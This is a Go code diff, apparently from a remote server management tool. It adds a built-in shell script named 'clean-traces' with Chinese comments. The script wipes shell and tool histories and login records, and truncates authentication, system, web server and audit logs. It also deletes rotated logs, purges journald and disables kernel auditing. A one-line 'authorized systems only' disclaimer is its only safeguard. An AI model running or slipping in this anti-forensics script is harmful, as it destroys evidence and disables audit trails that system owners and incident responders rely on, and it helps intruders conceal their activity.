@@ -12,8 +12,72 @@ func builtins() []Script {
 		{ID: "persist-audit", Name: "持久化项检查", Category: "persist", Shell: "sh", Builtin: true, Rev: 2, Timeout: 120,
 			Description: "检查 authorized_keys、cron、systemd、rc.local、ld.so.preload 等常见持久化位置，输出内容与修改时间",
 			Body:        persistAudit},
+		{ID: "clean-traces", Name: "清理登录痕迹", Category: "cleanup", Shell: "sh", Builtin: true, Rev: 1, Timeout: 60,
+			Description: "清理 shell / 工具历史、登录记录（wtmp/btmp/lastlog）、常见发行版系统日志、journald 与 audit 记录；非 root 只清当前用户痕迹。仅用于你拥有明确授权的系统",
+			Body:        cleanTraces},
 	}
 }
+
+// cleanTraces 清理登录与操作痕迹。仅用于你拥有明确授权的系统。
+// 全部用「文件是否存在」判断，兼容 Debian/Ubuntu、RHEL/CentOS、Alpine、Arch 等路径差异；
+// 非 root 时只清当前用户痕迹，系统日志需要 root。
+const cleanTraces = `#!/bin/sh
+# ===== 清理登录与操作痕迹（仅用于你拥有明确授权的系统）=====
+set -u
+U=$(id -u)
+echo "== 清理痕迹：$(hostname 2>/dev/null) / $(date 2>/dev/null) / uid=$U =="
+
+clean_file() { [ -e "$1" ] && : > "$1" 2>/dev/null && echo "  cleared $1"; }
+
+# 1) 当前交互会话的 shell 历史
+history -c 2>/dev/null || true
+unset HISTFILE 2>/dev/null || true
+HISTSIZE=0; export HISTSIZE
+
+# 2) 各 shell / 常用工具历史文件
+for f in "$HOME/.bash_history" "$HOME/.bash_history.save" "$HOME/.zsh_history" \
+         "$HOME/.zhistory" "$HOME/.sh_history" "$HOME/.ash_history" "$HOME/.history" \
+         "$HOME/.local/share/fish/fish_history" "$HOME/.viminfo" "$HOME/.lesshst" \
+         "$HOME/.python_history" "$HOME/.mysql_history" "$HOME/.psql_history" \
+         "$HOME/.sqlite_history" "$HOME/.node_repl_history" "$HOME/.wget-hsts"; do
+  clean_file "$f"
+done
+rm -rf "$HOME/.cache/bash" "$HOME/.cache/zsh" 2>/dev/null || true
+
+if [ "$U" = 0 ]; then
+  # 3) 登录记录（last / lastb / who 都读这些）
+  for f in /var/log/wtmp /var/log/btmp /var/log/lastlog /var/run/utmp /run/utmp; do
+    clean_file "$f"
+  done
+  # 4) 认证与系统日志：覆盖常见发行版路径，不存在会自动跳过
+  for f in /var/log/auth.log /var/log/secure /var/log/syslog /var/log/messages \
+           /var/log/maillog /var/log/cron /var/log/daemon.log /var/log/kern.log \
+           /var/log/apache2/access.log /var/log/apache2/error.log \
+           /var/log/httpd/access_log /var/log/httpd/error_log \
+           /var/log/nginx/access.log /var/log/nginx/error.log \
+           /var/log/mysql/error.log /var/log/audit/audit.log; do
+    clean_file "$f"
+  done
+  rm -f /var/log/*.gz /var/log/*.1 /var/log/*.old 2>/dev/null || true
+  # 5) journald（systemd 发行版）
+  if command -v journalctl >/dev/null 2>&1; then
+    journalctl --rotate >/dev/null 2>&1 || true
+    journalctl --vacuum-time=1s >/dev/null 2>&1 || true
+  fi
+  rm -rf /run/log/journal/* /var/log/journal/* 2>/dev/null || true
+  # 6) audit（启用审计的机器）
+  if command -v auditctl >/dev/null 2>&1; then auditctl -e 0 >/dev/null 2>&1 || true; fi
+  # 7) root 自己的历史
+  for f in /root/.bash_history /root/.zsh_history /root/.python_history /root/.mysql_history; do
+    clean_file "$f"
+  done
+  # 8) 本工具留下的临时文件
+  rm -rf /tmp/rcm_* /var/tmp/rcm_* 2>/dev/null || true
+else
+  echo "  非 root：只清理了当前用户痕迹；系统日志 / journald / audit 需要 root"
+fi
+echo "== 完成 =="
+`
 
 const webshellHunt = `#!/bin/sh
 # ===== WebShell 定位（只读）=====
